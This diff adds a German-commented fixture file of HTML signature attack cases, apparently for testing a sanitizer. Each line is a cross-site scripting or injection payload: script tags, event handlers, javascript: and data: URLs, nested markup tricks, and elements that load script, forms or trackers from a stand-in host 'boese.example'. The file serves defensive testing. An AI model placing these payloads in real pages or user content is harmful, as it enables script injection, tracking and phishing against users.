@@ -1,0 +1,33 @@
+# Angriffe auf die HTML-Signatur (#90, #99): eine Zeile je Fall; Zeilen mit # sind Kommentare.
+<script>alert(1)</script>Grüsse
+<SCRIPT SRC=https://boese.example/x.js></SCRIPT>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)><circle r=1></svg>
+<a href="javascript:alert(1)">Klick</a>
+<a href=" JaVaScRiPt:alert(1)">Klick</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Klick</a>
+<a href="vbscript:msgbox(1)">Klick</a>
+<p onclick="alert(1)" style="background:url(javascript:alert(1))">Text</p>
+<div onmouseover=alert(1)>Text</div>
+<iframe src="https://boese.example"></iframe>
+<object data="https://boese.example/x.swf"></object>
+<embed src="https://boese.example/x.swf">
+<form action="https://boese.example"><input name=p><button>Los</button></form>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>
+<style>body{background:url(https://boese.example/track.png)}</style>Text
+<link rel=stylesheet href=https://boese.example/x.css>
+<meta http-equiv="refresh" content="0;url=https://boese.example">
+<template><img src=x onerror=alert(1)></template>
+<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>
+<!--<img src=x onerror=alert(1)>-->Text
+<b><i><u onfocus=alert(1) autofocus tabindex=1>Text</u></i></b>
+<a href="https://schule.example" target="_blank" onclick="alert(1)" style="color:red">Web</a>
+<span style="position:fixed;top:0;left:0;width:100%;height:100%">Overlay</span>
+<a href="https://schule.example&quot; onmouseover=&quot;alert(1)">Web</a>
+<ScRiPt>alert(1)</sCrIpT><p>Ende</p>
+<img src="https://tracking.example/pixel.gif" width=1 height=1>
+<base href="https://boese.example/">
+<details open ontoggle=alert(1)>Text</details>
+<video><source onerror=alert(1)></video>
+<body onload=alert(1)>Text</body>
+<p>Grüsse 😀 مرحبا Ünïcödé</p>
